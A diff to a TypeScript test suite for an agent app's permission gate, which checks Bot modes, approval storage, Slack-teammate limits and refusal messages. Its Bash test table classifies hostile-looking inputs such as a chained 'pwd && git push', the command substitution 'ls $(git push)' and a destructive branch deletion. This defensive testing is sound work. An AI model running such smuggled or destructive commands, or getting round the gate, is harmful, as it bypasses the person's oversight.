@@ -33,6 +33,7 @@ import type {
   AppAdvisorAction,
   AppAdvisorRendererToolResponse,
   AppAdvisorWatcher,
+  ApprovalMode,
 } from '@canopy/desktop-shared/types';
 import {
   PERSONAL_WORKSPACE_CONTEXT,
@@ -44,6 +45,8 @@ import {
   DEFAULT_BOT_MODE_GATE_DEPS,
   NO_BOT_MODE_EXCEPTIONS,
   botApprovalContextKey,
+  botModeCapsStartedChat,
+  botModeStartedChatMode,
   botModeExceptionsFrom,
   botCallFingerprint,
   botModeHarnessRefusal,
@@ -81,6 +84,10 @@ import { authorizeCopilotNativeTool } from '../../copilot/tool-approval';
 import { authorizeOpenCodeNativeTool } from '@canopy/desktop-shared/node/opencode/tool-approval';
 import { CopilotToolAuthorization } from '@canopy/copilot-recipient/tool-authorization';
 import { BOT_MODE_CHECK_FAILED_MESSAGE } from '@canopy/desktop-shared/node/approvals/bot-mode-call';
+import {
+  checkWithBotMode,
+  type CodexBotModeCall,
+} from '@canopy/desktop-shared/node/agent/providers/codex/bot-mode-request';
 import { cursorCanopyMcpServerNames } from '@canopy/desktop-shared/lib/cursor-mcp-tool-call';
 import {
   approvedRunTransport,
@@ -121,6 +128,8 @@ import type {
 } from '@canopy/protocol/canopy-core';
 import type { ChatInputDeliveryRow } from '@canopy/protocol/remote-control/shell/input-delivery';
 import { resolveRunCheckPlan } from '../../app-advisor/run-check-reads';
+import { isMailTurnToolRead } from '../../app-advisor/bot-mode-mail-turn';
+import { isEgressHeldTriggerKind } from '@canopy/protocol/bots/bot-triggers';
 import {
   botModeOriginsStamp,
   keptRoutedBotModeOrigins,
@@ -131,6 +140,7 @@ import {
   routedSendBotModeOrigins,
   stampedBotModeOrigins,
   startedWorkBotModeOrigins,
+  TURN_BOT_MODE_EGRESS_HELD,
   TURN_BOT_MODE_FLOOR,
   turnBotModeOrigins,
   type TurnBotModeOrigins,
@@ -142,6 +152,7 @@ import {
   type StoredBotModeOrigins,
 } from '@canopy/protocol/bots/bot-mode-origins';
 import { buildUserMessage } from '@canopy/core-runtime/node/chat/state/services/chat-user-prompt-record';
+import type { ExternalAgentSender } from '@canopy/protocol/remote-control/shell/external-agent-sender';
 import { projectControllerHostOnly } from '../../remote-control/host/controller-host-only';
 import { assertUntrustedChatInput } from '../../agent-messaging/untrusted-input';
 import {
@@ -165,6 +176,7 @@ import {
 import {
   OTHER,
   PROJECT,
+  approvalsRoute,
   automationsServiceFake,
   botHomeMockFactory,
   botSettingsMockFactory,
@@ -323,7 +335,12 @@ import {
 } from '@canopy/protocol/bot-wake-check';
 import { MAX_AUTOMATION_IF_COMMAND_CHARS } from '@canopy/desktop-shared/lib/automations';
 import type { BotApprovalRow, BotRecord } from '@canopy/protocol/canopy-core';
-import { WorkerPipelineOwnerRequestSchema } from '@canopy/protocol/canopy-core';
+import type { ApprovalCheck } from '@canopy/desktop-shared/types';
+import {
+  isBotModeExceptable,
+  WorkerPipelineOwnerRequestSchema,
+} from '@canopy/protocol/canopy-core';
+import { botApprovalNoticeMessage } from '@canopy/core-runtime/node/bots/approval-notices';
 import {
   BOT_ACTION_TYPES,
   botActionSchema,
@@ -11200,8 +11217,10 @@ describe("A new Bot starts with its proposal's brief (CAN-9952)", () => {
 
         // Accepted proposals, each naming a Bot in main's registry.
         const f = fixture({ dir });
-        const { delivery } = followUps(f.store, mainPort);
-        const renamed = new Map<string, string>();
+        // An attempt's bound outlasts the case's own 30 s, so each brief
+        // below settles on its send's answer, never on a timed-out attempt.
+        const { delivery } = followUps(f.store, mainPort, 60_000);
+        const renamed = new Map<string, BotRecord['botId']>();
         const accepted = async (
           name: string,
           at: number,
@@ -11218,10 +11237,26 @@ describe("A new Bot starts with its proposal's brief (CAN-9952)", () => {
         const live = await accepted('Live', now);
         const deleted = await accepted('Deleted', now);
         const purged = await accepted('Purged', now);
-        let proposals = readFileSync(f.proposalsFile, 'utf8');
-        for (const [from, to] of renamed)
-          proposals = proposals.replaceAll(from, to);
-        writeFileSync(f.proposalsFile, proposals);
+        // Renamed through the store the delivery reads, so its briefs name
+        // these Bots. A rewrite in place keeps the file's inode and size, and
+        // its mtime too when the file system's clock hasn't ticked since the
+        // store's last write: the store would then keep the old IDs.
+        await f.store.run((tx) =>
+          tx.write(
+            tx.records.map((record) =>
+              record.result === null
+                ? record
+                : {
+                    ...record,
+                    result: {
+                      ...record.result,
+                      botId:
+                        renamed.get(record.result.botId) ?? record.result.botId,
+                    },
+                  },
+            ),
+          ),
+        );
         const briefs = async (): Promise<(string | undefined)[]> => {
           const service = f.makeService();
           const states: (string | undefined)[] = [];
@@ -12308,6 +12343,8 @@ describe('A Bot mode change leaves one row in its Primary chat over bots:setting
   // inside, as production's settings lock and chat-state transactions run.
   interface World {
     stored: BotMode | null;
+    /** CAN-10427: the Orchestrator's own mode, kept in preferences. */
+    orchestrator?: BotMode;
     messages: PersistedChatMessage[] | null;
     failRow: boolean;
     refuseSave: boolean;
@@ -12362,6 +12399,17 @@ describe('A Bot mode change leaves one row in its Primary chat over bots:setting
         if (world.refuseSave) throw new BotSettingsUnreadableError();
         if (patch.botMode !== undefined) world.stored = patch.botMode;
         return { ...normalizeBotSettings(undefined), botMode: world.stored };
+      },
+      orchestratorBotMode: {
+        read: async () => {
+          await tick();
+          return world.orchestrator;
+        },
+        save: async (mode) => {
+          await tick();
+          world.orchestrator = mode;
+          return world.orchestrator;
+        },
       },
       readAlwaysAllow: () => Promise.resolve(false),
       setAlwaysAllow: () => Promise.resolve(),
@@ -12562,6 +12610,40 @@ describe('A Bot mode change leaves one row in its Primary chat over bots:setting
     expect(rows(failing)).toEqual([
       expect.objectContaining({
         botModeChange: { mode: 'read-only', sequence: 1 },
+      }),
+    ]);
+  });
+
+  it("leaves the Orchestrator's own mode change in its Primary chat the same way (CAN-10427)", async () => {
+    const w = world();
+    const handlers = route(w);
+    const saveOrchestrator = (botMode: BotMode): Promise<unknown> =>
+      handlers.save(event, {
+        botId: APP_ADVISOR_BOT_ID,
+        kind: 'botMode',
+        botMode,
+      });
+    // Two windows choosing at once: saved and recorded in order.
+    await Promise.all([
+      saveOrchestrator('asks-first'),
+      saveOrchestrator('autopilot'),
+    ]);
+    // A retry of the same mode writes no second row.
+    await expect(saveOrchestrator('autopilot')).resolves.toEqual({
+      kind: 'botMode',
+      botMode: 'autopilot',
+    });
+    expect(w.orchestrator).toBe('autopilot');
+    // No custom Bot's mode changed.
+    expect(w.stored).toBe('asks-first');
+    expect(rows(w)).toEqual([
+      expect.objectContaining({
+        text: 'Mode changed to Asks first by you.',
+        botModeChange: { mode: 'asks-first', sequence: 1 },
+      }),
+      expect.objectContaining({
+        text: 'Mode changed to Autopilot by you.',
+        botModeChange: { mode: 'autopilot', sequence: 2 },
       }),
     ]);
   });
@@ -13345,7 +13427,7 @@ describe('Bot mode shell and native tools (CAN-10155)', () => {
   const BLOCKED =
     "This Bot is on Read-only, which doesn't allow this action. The call didn't run.";
   const askText = (label: string): string =>
-    `This Bot is on ${label}, so this action needs the person's approval, and approvals aren't available yet. The call didn't run now; check the current state before retrying.`;
+    `This Bot is on ${label}, so this action needs the person's approval, and it can't be requested from here. The call didn't run; continue without it, or ask the person to do it or to change the Bot's mode.`;
   let dir: string;
   beforeEach(() => {
     dir = mkdtempSync(join(tmpdir(), 'can-10155-'));
@@ -13368,7 +13450,17 @@ describe('Bot mode shell and native tools (CAN-10155)', () => {
       ['WebFetch', { url: 'https://slack.com./api/x' }, 'send-message'],
       ['WebFetch', { url: 'not a url' }, 'shell'],
       ['KillShell', {}, 'local-change'],
-      ['Bash', { command: 'git status' }, 'shell'],
+      // One read-only command from a closed list is a read; anything
+      // chained, quoted, expanded or redirected is shell.
+      ['Bash', { command: 'git status' }, 'read'],
+      ['Bash', { command: 'pwd' }, 'read'],
+      ['Bash', { command: 'git push' }, 'shell'],
+      ['Bash', { command: 'git branch -D main' }, 'shell'],
+      ['Bash', { command: 'git diff --output=/tmp/x' }, 'shell'],
+      ['Bash', { command: 'pwd && git push' }, 'shell'],
+      ['Bash', { command: 'ls $(git push)' }, 'shell'],
+      ['Bash', {}, 'shell'],
+      ['PowerShell', { command: 'pwd' }, 'shell'],
       ['Skill', {}, 'shell'],
       ['Monitor', {}, 'shell'],
       ['PowerShell', {}, 'shell'],
@@ -13460,14 +13552,16 @@ describe('Bot mode shell and native tools (CAN-10155)', () => {
     }
   });
 
-  it('reads nothing unless both switches are on and the chat is a Bot', async () => {
+  it('reads no mode unless both switches are on and the chat is a Bot', async () => {
     for (const flags of [
       { main: false, shell: false },
       { main: true, shell: false },
       { main: false, shell: true },
     ]) {
       const { deps, readMode } = fake([effective('read-only')], flags);
-      expect(botModeToolRefusal(chat(dir), 'Bash', {}, deps)).toBeNull();
+      // A Bot's chat reads only its turn, which holds no Gmail event here
+      // (CAN-10525).
+      expect(await botModeToolRefusal(chat(dir), 'Bash', {}, deps)).toBeNull();
       expect(botModeWatchRefusal(row(BOT), deps)).toBeNull();
       expect(
         botModeHarnessRefusal(request(BOT), 'codex', TURN, deps),
@@ -13533,8 +13627,17 @@ describe('Bot mode shell and native tools (CAN-10155)', () => {
     for (const [mode, text] of expected) {
       const { deps, asked } = fake([effective(mode)]);
       expect(
-        await botModeToolRefusal(chat(dir), 'Bash', { command: 'ls' }, deps),
+        await botModeToolRefusal(
+          chat(dir),
+          'Bash',
+          { command: 'git push' },
+          deps,
+        ),
       ).toBe(text);
+      // A read-only command is a read on every mode.
+      expect(
+        await botModeToolRefusal(chat(dir), 'Bash', { command: 'ls' }, deps),
+      ).toBeNull();
       expect(await botModeWatchRefusal(row(BOT), deps)).toBe(text);
       // A write outside the folder is shell too.
       expect(
@@ -16084,8 +16187,9 @@ describe('Bot mode approvals store (CAN-10157 S6a)', () => {
   const pendingId = async (
     store: BotApprovalStore,
     request = call(),
+    toolUseId = 'toolu_1',
   ): Promise<string> => {
-    const result = await store.resolve(request, 'toolu_1');
+    const result = await store.resolve(request, toolUseId);
     if (result.kind !== 'awaiting') throw new Error(result.kind);
     return result.approvalId;
   };
@@ -16276,10 +16380,13 @@ describe('Bot mode approvals store (CAN-10157 S6a)', () => {
       created: true,
     });
 
-    const second = await pendingId(open(), {
-      ...native,
-      fingerprint: sha('rm y'),
-    });
+    // A new tool use has its own id: toolu_1's claim admits only toolu_1
+    // again (CAN-10415 R3).
+    const second = await pendingId(
+      open(),
+      { ...native, fingerprint: sha('rm y') },
+      'toolu_4',
+    );
     await open().answer({
       approvalId: second,
       expectedRevision: 1,
@@ -17669,6 +17776,142 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
       expect(message).not.toContain('CANARY');
   });
 
+  it("takes each Slack turn's limit from its own starter: a teammate's message never caps the owner's turn (CAN-10434)", async () => {
+    // Messages as a Bot's Slack chat stores them: no input-delivery rows,
+    // each attributed to the verified Slack sender; a teammate's carries
+    // the ambient prefix (CAN-9801).
+    const sender = (
+      clientName = 'Slack',
+      verified = true,
+    ): ExternalAgentSender => ({
+      kind: 'external_agent',
+      connectionId: '00000000-0000-4000-8000-000000000001',
+      clientName,
+      verified,
+      userId: '00000000-0000-4000-8000-000000000002',
+    });
+    const slack = (id: string, agentSent = sender()): PersistedChatMessage => ({
+      id,
+      role: 'user',
+      userMessageSource: 'human',
+      remoteInput: true,
+      agentSent,
+      blocks: [{ type: 'text', text: 'x' }],
+      timestamp: 1,
+    });
+    const TEAM = 'ambient-00000000-0000-4000-8000-00000000000a';
+    const OWNER = '00000000-0000-4000-8000-00000000000b';
+    const LATER = 'ambient-00000000-0000-4000-8000-00000000000c';
+    const page = { messages: [slack(TEAM), slack(OWNER), slack(LATER)] };
+    const settled = (root: string): TurnRecord & { endedAtMs: number } => ({
+      ...record(root),
+      endedAtMs: 2,
+    });
+    const active = (
+      userMessageId: string,
+    ): NonNullable<TurnOriginsRuntime['activeTurn']> => ({
+      userMessageId,
+      startedAt: 1,
+    });
+    // A teammate's turn, then the owner's mention: the owner's turn is the
+    // owner's own, whether or not the record has seen it yet.
+    const ownerAfterTeam = {
+      turn: { ...idle, lastEnded: settled(TEAM), current: record(OWNER) },
+    };
+    expect(read(ownerAfterTeam, [], page)).toEqual(set());
+    const lagging = {
+      turn: { ...idle, lastEnded: settled(TEAM) },
+      activeTurn: active(OWNER),
+    };
+    expect(read(lagging, [], page)).toEqual(set());
+    // A teammate's turn still recorded as running may have a call in
+    // flight, and a task it names can't be placed: both stay the floor.
+    expect(
+      read(
+        { turn: { ...idle, current: record(TEAM) }, activeTurn: active(OWNER) },
+        [],
+        page,
+      ),
+    ).toBe(TURN_BOT_MODE_FLOOR);
+    expect(
+      read(
+        {
+          ...lagging,
+          turn: {
+            ...lagging.turn,
+            background: {
+              native: [{ id: 'bg', spawnedByTurnId: `turn-${TEAM}` }],
+              managed: { live: 0, queued: 0 },
+            },
+          },
+        },
+        [],
+        page,
+      ),
+    ).toBe(TURN_BOT_MODE_FLOOR);
+    // The reverse: a teammate's turn after the owner's stays Read-only.
+    const teamAfterOwner = {
+      turn: { ...idle, lastEnded: settled(OWNER), current: record(LATER) },
+    };
+    expect(read(teamAfterOwner, [], page)).toBe(TURN_BOT_MODE_FLOOR);
+    expect(
+      read(
+        {
+          turn: { ...idle, lastEnded: settled(OWNER) },
+          activeTurn: active(LATER),
+        },
+        [],
+        page,
+      ),
+    ).toBe(TURN_BOT_MODE_FLOOR);
+    expect(read(turn(TEAM), [], page)).toBe(TURN_BOT_MODE_FLOOR);
+    // A teammate's turn that started after the host's recorded one is its
+    // own, not an earlier turn's.
+    expect(
+      read(
+        {
+          ...lagging,
+          turn: { ...idle, lastEnded: { ...settled(TEAM), startedAtMs: 5 } },
+        },
+        [],
+        page,
+      ),
+    ).toBe(TURN_BOT_MODE_FLOOR);
+    // A teammate's message is Read-only whatever its row says of itself.
+    const kept = row(typed(TEAM, { agentSent: sender(), botModeOrigins: [] }));
+    expect(read(turn(TEAM), [kept], page)).toBe(TURN_BOT_MODE_FLOOR);
+    expect(requestTurnBotModeOrigins(kept.payload)).toBe(TURN_BOT_MODE_FLOOR);
+    // Only the owner's own chat apps are a person: a webhook, Linear, Bot
+    // triggers or an unverified agent of the same name stay the floor.
+    for (const other of [
+      sender('Webhook'),
+      sender('Workflow webhook'),
+      sender('Linear'),
+      sender('Bot triggers'),
+      sender('Slack', false),
+    ])
+      expect(read(turn('x'), [], { messages: [slack('x', other)] })).toBe(
+        TURN_BOT_MODE_FLOOR,
+      );
+    for (const app of ['Telegram', 'Discord'])
+      expect(
+        read(turn('x'), [], { messages: [slack('x', sender(app))] }),
+      ).toEqual(set());
+    // At the gate: the owner's turn on Autopilot makes the change; the
+    // teammate's is refused in the carried limit's words.
+    const modes = new Map([[ACTING, mode('autopilot')]]);
+    const owner = gateDeps(modes, () => read(ownerAfterTeam, [], page));
+    expect((await decide(owner.deps, 'dispatch_action', git)).reason).toBe(
+      'allowed',
+    );
+    const team = gateDeps(modes, () => read(teamAfterOwner, [], page));
+    expect(await decide(team.deps, 'dispatch_action', git)).toEqual({
+      reason: 'blocked',
+      message:
+        "This work is limited to Read-only, which doesn't allow this action. The call didn't run.",
+    });
+  });
+
   it('reads the route chat’s turn, and a send whose turn it cannot read starts nothing while modes are on', async () => {
     const runtime = {
       watcherDestination: { projectId: APP_ADVISOR_PROJECT_ID, ...CHAT },
@@ -17801,7 +18044,7 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
     const { deps: base, readTurnOrigins } = gateDeps(modes, () => turnSet);
     const deps: BotModeGateDeps = { ...base, isShellEnabled: () => true };
     const ask =
-      "This work is limited to Asks first, so this action needs the person's approval, and approvals aren't available yet. The call didn't run now; check the current state before retrying.";
+      "This work is limited to Asks first, so this action needs the person's approval, and it can't be requested from here. The call didn't run; continue without it, or ask the person to do it or to change the Bot's mode.";
     // A native tool call: the turn running in the chat, read per call.
     expect(
       await botModeToolRefusal({ ...destination, ...TURN }, 'Bash', {}, deps),
@@ -17994,7 +18237,7 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
     ): Promise<BotModeRefusal | null> | null =>
       worktreeToolBotModeRefusal(wt, key, args, using);
     const blocked =
-      "This work is limited to Read-only, which doesn't allow this action. The call didn't run.";
+      "This work is limited to Read-only, the Bot mode of a Bot that started it, which doesn't allow this action. The call didn't run. To allow it, the person can raise that Bot's mode from the mode badge in its chat header, or switch this chat to Full access, which lifts every limit in this chat.";
 
     // Read-only: a write is refused on every path, a read runs.
     expect((await tool('set_base_branch'))?.error).toMatchObject({
@@ -18077,10 +18320,12 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
         actionKey: null,
       });
 
-    // A garbled set is the Read-only floor; a starter that is gone allows
-    // only reads.
+    // A garbled set is the Read-only floor, which no Bot's mode lifts, so
+    // its copy names no Bot; a starter that is gone allows only reads.
     turnSet = TURN_BOT_MODE_FLOOR;
-    expect(await botModeToolRefusal(wt, 'Bash', {}, deps)).toBe(blocked);
+    expect(await botModeToolRefusal(wt, 'Bash', {}, deps)).toBe(
+      "The Bots that started this work couldn't be read, so only reads are allowed now. The call didn't run. To allow it, the person can switch this chat to Full access, which lifts every limit in this chat.",
+    );
     expect(await tool('search_code_graph')).toBeNull();
     turnSet = set(GONE);
     expect((await tool('set_base_branch'))?.error.reason).toBe(
@@ -18117,11 +18362,14 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
     expect(await botModeToolRefusal(wt, 'Bash', {}, deps)).toBeNull();
     expect(readMode).not.toHaveBeenCalled();
 
-    // A watch row a Bot-started worktree turn armed keeps its stamp.
+    // A watch row a Bot-started worktree turn armed keeps its stamp. It
+    // names no chat, so no chat setting lifts it.
     modes.set(A, mode('read-only'));
+    const watchBlocked =
+      "This work is limited to Read-only, which doesn't allow this action. The call didn't run.";
     expect(
       await botModeWatchRefusal({ projectId: 'p', botModeOrigins: [A] }, deps),
-    ).toBe(blocked);
+    ).toBe(watchBlocked);
     expect(
       botModeWatchRefusal({ projectId: 'p', botModeOrigins: undefined }, deps),
     ).toBeNull();
@@ -18130,7 +18378,7 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
     // Autopilot; a person's own request and a seamed harness are unchanged.
     const fromA = { ...sent('u', A, [A]), projectId: 'p' };
     const blockedHarness =
-      'This work is limited to Read-only. With this model a Bot runs only on Autopilot, so choose a Claude model or Autopilot. Nothing ran.';
+      "This work is limited to Read-only, the Bot mode of a Bot that started it. With this model that limit allows nothing, so choose a Claude model. Nothing ran. To allow it, the person can raise that Bot's mode from the mode badge in its chat header, or switch this chat to Full access, which lifts every limit in this chat.";
     expect(await botModeHarnessRefusal(fromA, 'codex', TURN, deps)).toBe(
       blockedHarness,
     );
@@ -18148,6 +18396,158 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
     ).toBeNull();
     modes.set(A, mode('autopilot'));
     expect(await botModeHarnessRefusal(fromA, 'codex', TURN, deps)).toBeNull();
+
+    // The chat's own Full access replaces the limit of every Bot that
+    // started its turn, on each entry point that names the chat. Any other
+    // access mode, or one that can't be read, keeps the limit.
+    modes.set(A, mode('read-only'));
+    turnSet = set(A);
+    // Without Full access the same calls are refused.
+    expect(
+      await botModeToolRefusal(wt, 'Bash', { command: 'git push' }, deps),
+    ).toBe(blocked);
+    let access: ApprovalMode | null = 'full-access';
+    const readChatAccessMode = jest.fn<Promise<ApprovalMode | null>, [unknown]>(
+      () => Promise.resolve(access),
+    );
+    // A harness with no per-call check is decided once, before the turn's
+    // session exists, by the mode the send's turn will run at.
+    const readSendAccessMode = jest.fn<
+      Promise<ApprovalMode | null>,
+      [ChatSendMessageRequest]
+    >(() => Promise.resolve(access));
+    const chatAccess: BotModeGateDeps = {
+      ...deps,
+      readChatAccessMode,
+      readSendAccessMode,
+    };
+    const push = { command: 'git push' };
+    expect(await tool('set_base_branch', {}, chatAccess)).toBeNull();
+    expect(await botModeToolRefusal(wt, 'Bash', push, chatAccess)).toBeNull();
+    expect(
+      await botModeHarnessRefusal(fromA, 'codex', TURN, chatAccess),
+    ).toBeNull();
+    expect(readChatAccessMode).toHaveBeenCalledWith({
+      projectId: 'p',
+      ...CHAT,
+    });
+    expect(readSendAccessMode).toHaveBeenCalledWith(fromA);
+    // A send whose turn runs below Full access keeps the limit, whatever the
+    // chat's live mode says.
+    readSendAccessMode.mockResolvedValueOnce('ask');
+    expect(await botModeHarnessRefusal(fromA, 'codex', TURN, chatAccess)).toBe(
+      blockedHarness,
+    );
+    readSendAccessMode.mockRejectedValueOnce(new Error('unreadable'));
+    expect(await botModeHarnessRefusal(fromA, 'codex', TURN, chatAccess)).toBe(
+      blockedHarness,
+    );
+    expect(
+      await botModeWatchRefusal(
+        { projectId: 'p', botModeOrigins: [A] },
+        chatAccess,
+      ),
+    ).toBe(watchBlocked);
+    for (const next of ['ask', 'auto', null] as const) {
+      access = next;
+      expect(await botModeToolRefusal(wt, 'Bash', push, chatAccess)).toBe(
+        blocked,
+      );
+      expect(
+        await botModeHarnessRefusal(fromA, 'codex', TURN, chatAccess),
+      ).toBe(blockedHarness);
+    }
+    access = 'full-access';
+    readChatAccessMode.mockRejectedValueOnce(new Error('unreadable'));
+    expect(await botModeToolRefusal(wt, 'Bash', push, chatAccess)).toBe(
+      blocked,
+    );
+    // A Bot's own chat keeps its own mode: its access mode is never read.
+    readChatAccessMode.mockClear();
+    expect(
+      await botModeToolRefusal(
+        { ...destination, ...TURN },
+        'Bash',
+        push,
+        chatAccess,
+      ),
+    ).not.toBeNull();
+    expect(readChatAccessMode).not.toHaveBeenCalled();
+
+    // A chat a Bot-limited turn starts never begins on Full access
+    // (CAN-10431): the calling turn's Bots below Autopilot, or a mode that
+    // can't be read, cap it; a person's own turn and Autopilot don't.
+    const caps = (
+      caller: Parameters<typeof botModeCapsStartedChat>[0],
+      using: BotModeGateDeps = deps,
+    ): Promise<boolean> => botModeCapsStartedChat(caller, using);
+    expect(await caps(wt)).toBe(true);
+    modes.set(A, mode('decides-small-things'));
+    expect(await caps(wt)).toBe(true);
+    expect(await caps({ ...destination, ...TURN })).toBe(true);
+    turnSet = set(GONE);
+    expect(await caps(wt)).toBe(true);
+    turnSet = set(A);
+    modes.set(A, mode('autopilot'));
+    expect(await caps(wt)).toBe(false);
+    turnSet = set();
+    expect(await caps(wt)).toBe(false);
+    turnSet = set(A);
+    modes.set(A, mode('read-only'));
+    expect(await caps({ ...wt, chatTurn: false })).toBe(false);
+    expect(await caps(undefined)).toBe(false);
+    expect(await caps(wt, { ...deps, isEnabled: () => false })).toBe(false);
+    // The mode the started chat begins in: Full access becomes Accept edits
+    // when capped; any other mode is kept and reads nothing.
+    expect(await botModeStartedChatMode('full-access', wt, deps)).toBe('auto');
+    readMode.mockClear();
+    readTurnOrigins.mockClear();
+    expect(await botModeStartedChatMode('ask', wt, deps)).toBe('ask');
+    expect(await botModeStartedChatMode('auto', wt, deps)).toBe('auto');
+    expect(readMode).not.toHaveBeenCalled();
+    expect(readTurnOrigins).not.toHaveBeenCalled();
+    modes.set(A, mode('autopilot'));
+    expect(await botModeStartedChatMode('full-access', wt, deps)).toBe(
+      'full-access',
+    );
+
+    // The real reader: the chat's live mode, bounded by a pending switch;
+    // unknown before its session sets one.
+    const live = { projectId: 'p', ...CHAT };
+    const readLive = DEFAULT_BOT_MODE_GATE_DEPS.readChatAccessMode;
+    expect(readLive).toBeDefined();
+    if (readLive !== undefined) {
+      // The registry instance the gate's own import reads.
+      const {
+        beginApprovalModeTransition,
+        clearLiveApprovalMode,
+        endApprovalModeTransition,
+        setLiveApprovalMode,
+      } = await import('../../approvals/live-approval-modes');
+      let switching: number | undefined;
+      try {
+        clearLiveApprovalMode('p', CHAT.worktreeId, CHAT.chatId);
+        expect(await readLive(live)).toBeNull();
+        setLiveApprovalMode('p', CHAT.worktreeId, CHAT.chatId, 'full-access');
+        expect(await readLive(live)).toBe('full-access');
+        switching = beginApprovalModeTransition(
+          'p',
+          CHAT.worktreeId,
+          CHAT.chatId,
+          'ask',
+        );
+        expect(await readLive(live)).toBe('ask');
+      } finally {
+        if (switching !== undefined)
+          endApprovalModeTransition(
+            'p',
+            CHAT.worktreeId,
+            CHAT.chatId,
+            switching,
+          );
+        clearLiveApprovalMode('p', CHAT.worktreeId, CHAT.chatId);
+      }
+    }
 
     // The switch off: nothing is read and nothing changes.
     readTurnOrigins.mockClear();
@@ -18378,7 +18778,7 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
       return [
         (await worktreeToolBotModeRefusal(caller, 'set_base_branch', {}, deps))
           ?.error.reason ?? null,
-        await bound('Bash', { command: 'ls' }),
+        await bound('Bash', { command: 'git push' }),
         await bound('Write', write),
         await botModeToolRefusal({ ...caller, cwd: dir }, 'Bash', {}, deps),
         stamp,
@@ -18425,7 +18825,7 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
     // stamp in tests is the real reader's: no tab here, so the floor, which
     // the watch row then refuses.
     const limited =
-      "This work is limited to Read-only, which doesn't allow this action. The call didn't run.";
+      "This work is limited to Read-only, the Bot mode of a Bot that started it, which doesn't allow this action. The call didn't run. To allow it, the person can raise that Bot's mode from the mode badge in its chat header, or switch this chat to Full access, which lifts every limit in this chat.";
     const declared = await entries({ projectId: 'p', ...CHAT, chatTurn: true });
     expect(declared.slice(0, 4)).toEqual([
       'blocked',
@@ -18456,8 +18856,14 @@ describe('Bot mode origins of a turn (CAN-10162 C1b)', () => {
       chatTurn: true,
     });
     expect(floored[0]).toBe('blocked');
-    for (const refusal of [...floored.slice(1, 4), floored[5], floored[6]])
-      expect(refusal).toEqual(expect.stringContaining('Read-only'));
+    for (const refusal of [...floored.slice(1, 4), floored[6]])
+      expect(refusal).toEqual(
+        expect.stringContaining(
+          "The Bots that started this work couldn't be read",
+        ),
+      );
+    // A watch row names no chat, so it keeps the plain Read-only copy.
+    expect(floored[5]).toEqual(expect.stringContaining('Read-only'));
     expect(floored[4]).toBe(BOT_MODE_ORIGINS_FLOOR);
     switchOn.mockRestore();
   });
@@ -19543,6 +19949,648 @@ describe('Bot mode approval gate and RunApprovedAction (CAN-10157 S6c)', () => {
   });
 });
 
+describe('Bot shell and MCP calls below Autopilot ask the person (CAN-10415)', () => {
+  const PROJECT = 'bot--01hx0000000000000000000000';
+  const found = botIdForProjectId(PROJECT);
+  if (found === null) throw new Error('not a Bot project id');
+  const BOT = found;
+  const chat = { projectId: PROJECT, worktreeId: 'w1', chatId: 'c1' };
+  const CANARY = 'canary-10415-do-not-echo';
+  const ORG: WorkspaceContext = { kind: 'organization', organizationId: 'o1' };
+  const SAVE_ISSUE = 'mcp__claude_ai_Linear__save_issue';
+  let dir: string;
+  let mode: BotMode;
+  let account: string | null;
+  let clock: Date;
+  // A fresh store per call models a restart or a second process; providers
+  // give every tool use its own id.
+  const open = (): BotApprovalStore =>
+    createBotApprovalStore({
+      filePath: join(dir, 'bot-approvals.json'),
+      now: () => clock,
+      log: () => undefined,
+    });
+  const deps = (): BotModeGateDeps => ({
+    isEnabled: () => true,
+    isShellEnabled: () => true,
+    resolveActingBot: (projectId) =>
+      projectId === PROJECT
+        ? Promise.resolve(BOT)
+        : Promise.reject(new Error('not a Bot')),
+    readContext: () => Promise.resolve(ORG),
+    readMode: () =>
+      Promise.resolve({
+        mode,
+        source: 'bot' as const,
+        cappedByOrg: false,
+        orgMaxMode: null,
+      }),
+    // Would lift anything it is asked about: a native call never asks.
+    exceptions: { isAlwaysAllowed: () => Promise.resolve(true) },
+    readAccountId: () => Promise.resolve(account),
+    approvals: {
+      resolve: (request, toolUseId) => open().resolve(request, toolUseId),
+      list: async () => open().list(),
+      claim: (params) => open().claim(params),
+    },
+    readTurnOrigins: () => Promise.resolve(PERSON_TURN),
+  });
+  // One check of a tool use, as Claude's PreToolUse hook, canUseTool and
+  // the check after a card each make it.
+  const check = (
+    tool: string,
+    input: unknown,
+    toolUseId?: string,
+    of: { worktreeId: string; chatId: string } = chat,
+  ): Promise<string | null> =>
+    Promise.resolve(
+      botModeToolRefusal(
+        {
+          projectId: PROJECT,
+          ...of,
+          chatTurn: true,
+          ...(toolUseId === undefined ? {} : { toolUseId }),
+        },
+        tool,
+        input,
+        deps(),
+      ),
+    );
+  const bash = (description = 'search'): Record<string, unknown> => ({
+    command: `git grep ${CANARY}`,
+    description,
+  });
+  const waits = (label: string, phrase: string): string =>
+    `This Bot is on ${label}, so ${phrase} waits for the person's approval. Don't retry it or work around it; continue with work that doesn't depend on it, or end your turn. You'll get a message when they answer.`;
+  const rows = (): Promise<readonly BotApprovalRow[]> => open().list();
+  const answer = async (
+    decision: 'approved' | 'declined',
+    alwaysAllow?: boolean,
+  ): Promise<BotApprovalRow> => {
+    const [row] = (await rows()).filter((r) => r.state === 'pending');
+    if (row === undefined) throw new Error('no pending row');
+    await expect(
+      open().answer({
+        approvalId: row.approvalId,
+        expectedRevision: row.revision,
+        decision,
+        ...(alwaysAllow === undefined ? {} : { alwaysAllow }),
+      }),
+    ).resolves.toMatchObject({ kind: 'ok' });
+    return row;
+  };
+  beforeEach(() => {
+    dir = mkdtempSync(join(tmpdir(), 'can-10415-'));
+    mode = 'decides-small-things';
+    account = 'acct-1';
+    clock = new Date('2026-12-17T09:00:00.000Z');
+  });
+  afterEach(() => rmSync(dir, { recursive: true, force: true }));
+
+  it('holds a Bash call as one native request keyed by what runs; a retry joins it; nothing echoes the call', async () => {
+    const first = await check('Bash', bash(), 'toolu_1');
+    expect(first).toBe(waits('Decides small things', 'a shell command'));
+    // A retry with new free text is the same call.
+    expect(await check('Bash', bash('again'), 'toolu_2')).toBe(first);
+    expect(first).not.toContain(CANARY);
+    const held = await rows();
+    expect(held).toHaveLength(1);
